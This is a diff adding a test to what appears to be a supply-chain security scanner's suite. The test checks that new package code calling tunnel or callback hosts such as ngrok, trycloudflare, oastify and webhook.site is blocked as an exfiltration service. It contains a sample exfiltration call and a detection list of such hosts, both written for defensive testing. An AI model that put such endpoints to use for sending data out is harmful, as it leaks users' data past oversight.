@@ -191,3 +191,12 @@ def test_secrets_in_findings_are_redacted():
     text = json.dumps(rep.as_dict())
     assert tok not in text and "[redacted]" in text
     assert rules.redact("https://user:pass@host.example/x") == "https://[redacted]@host.example/x"
+
+
+def test_tunnel_hosts_are_exfil_services():
+    for host in ("ab-12.ngrok.io", "ab12.ngrok-free.app", "some-words.trycloudflare.com", "x.oastify.com", "webhook.site"):
+        rep = run(pkg("1.0.0"), pkg("1.0.1", {"lib.js": f"send('https://{host}/x')".encode()}))
+        assert rep.blocked and "new-capability:exfil_service" in rule_names(rep), host
+    # the service's own site, e.g. a docs link, is not a tunnel
+    rep = run(pkg("1.0.0"), pkg("1.0.1", {"lib.js": b"// see https://ngrok.io"}))
+    assert not rep.findings
